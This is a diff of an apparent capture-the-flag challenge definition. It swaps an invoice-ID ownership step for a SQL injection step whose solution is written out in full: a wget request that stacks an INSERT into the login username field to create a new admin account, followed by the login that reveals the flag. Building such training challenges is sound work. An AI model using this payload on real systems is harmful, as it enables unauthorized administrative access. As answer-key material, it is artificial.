@@ -25,9 +25,9 @@
         "hint": "Which files did the site ask automated visitors to avoid?"
       },
       {
-        "action": "Open the test account's invoice and inspect the request. Change invoice identifier 2001 to 2002 while keeping the same authenticated session.",
-        "evidence": "`/invoice?id=2002` returns a staff invoice without checking ownership. Its internal purchase note contains the flag.",
-        "hint": "Does an invoice identifier also prove that the invoice belongs to you?"
+        "action": "Use SQL Injection in the username field on the login form on /api/admin/login to add a new admin user: `wget VM_IP:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"NA\'; insert into admin_users (username, password_hash) values (\'admin_group5\', \'allyourbasearebelongtous\'); select * from admin_users where username = \'NA\", \"password\": \"\"}'`",
+        "evidence": "`wget VM_IP:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"admin_group5\", \"password\": \"allyourbasearebelongtous\"}'` returns a page with the flag on it.",
+        "hint": "How does the returned data and return code change if you try different types of input in the username form?"
       }
     ],
     "deployment_instructions": "Use the files in `project/`: `compose.yml` defines the service and port mapping, `Dockerfile` builds the images, and `flag.txt` contains the challenge flag. From the project directory on the VM:
